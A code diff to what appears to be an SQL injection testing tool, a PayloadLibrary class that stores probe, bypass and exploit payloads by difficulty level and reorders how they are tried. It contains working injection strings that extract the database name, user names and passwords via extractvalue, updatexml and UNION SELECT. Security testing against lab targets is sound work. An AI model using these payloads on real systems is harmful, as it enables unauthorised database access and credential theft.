@@ -66,7 +66,7 @@ class PayloadLibrary:
             bypass={
                 "medium": [
                     "1 AND extractvalue(1,concat(0x7e,(SELECT database())))#",
-                    "1' AND updatexml(1,concat(0x7e,(SELECT user FROM users LIMIT 1)),1)#",
+                    "1 AND updatexml(1,concat(0x7e,(SELECT user FROM users LIMIT 1)),1)#",
                 ],
                 "high": ["1' AND 1=0 UNION SELECT null,concat(user,0x3a,password) FROM users LIMIT 1-- -"],
             },
@@ -196,10 +196,16 @@ class PayloadLibrary:
             normalized_level = "low"
         payload_set = self.get(method, normalized_level)
         rows: list[tuple[str, str]] = []
-        rows.extend(("probe", payload) for payload in payload_set.probe)
-        rows.extend(("exploit", payload) for payload in payload_set.exploit)
-        rows.extend(("bypass", payload) for payload in payload_set.bypass.get(normalized_level, []))
-        rows.extend(("probe", payload) for payload in payload_set.probe_by_level.get(normalized_level, []))
+        if normalized_level in ("medium", "high"):
+            rows.extend(("probe", payload) for payload in payload_set.probe_by_level.get(normalized_level, []))
+            rows.extend(("probe", payload) for payload in payload_set.probe)
+            rows.extend(("bypass", payload) for payload in payload_set.bypass.get(normalized_level, []))
+            rows.extend(("exploit", payload) for payload in payload_set.exploit)
+        else:
+            rows.extend(("probe", payload) for payload in payload_set.probe)
+            rows.extend(("exploit", payload) for payload in payload_set.exploit)
+            rows.extend(("bypass", payload) for payload in payload_set.bypass.get(normalized_level, []))
+            rows.extend(("probe", payload) for payload in payload_set.probe_by_level.get(normalized_level, []))
 
         candidates: list[dict] = []
         seen_payloads: set[str] = set()
